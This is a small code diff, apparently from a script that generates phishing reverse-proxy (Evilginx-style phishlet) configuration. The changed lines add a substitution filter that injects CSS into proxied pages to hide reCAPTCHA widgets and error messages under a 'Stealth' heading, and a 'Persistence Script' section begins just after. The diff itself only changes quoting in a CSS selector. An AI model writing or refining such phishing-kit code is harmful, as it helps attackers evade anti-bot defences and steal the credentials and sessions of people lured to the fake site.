@@ -112,7 +112,8 @@ landing_path:
 
             # 2. Recaptcha Suppression (Stealth)
             # Inject CSS to hide the error box effectively
-            hide_css = '<style>.rc-anchor-error-msg-container,.g-recaptcha,.recaptcha-checkbox-border,iframe[src*="recaptcha"]{display:none !important;visibility:hidden !important;opacity:0 !important;}</style>'
+            # FIX: Removed quotes around 'recaptcha' in CSS selector to avoid YAML escaping issues
+            hide_css = '<style>.rc-anchor-error-msg-container,.g-recaptcha,.recaptcha-checkbox-border,iframe[src*=recaptcha]{display:none !important;visibility:hidden !important;opacity:0 !important;}</style>'
             sub_filters.append(f'  - {{triggers_on: "{domain}", orig_sub: "{subdomain}", domain: "{domain}", search: "</head>", replace: "{hide_css}</head>", mimes: ["text/html"]}}')
             
             # 3. Persistence Script (Spiderman)
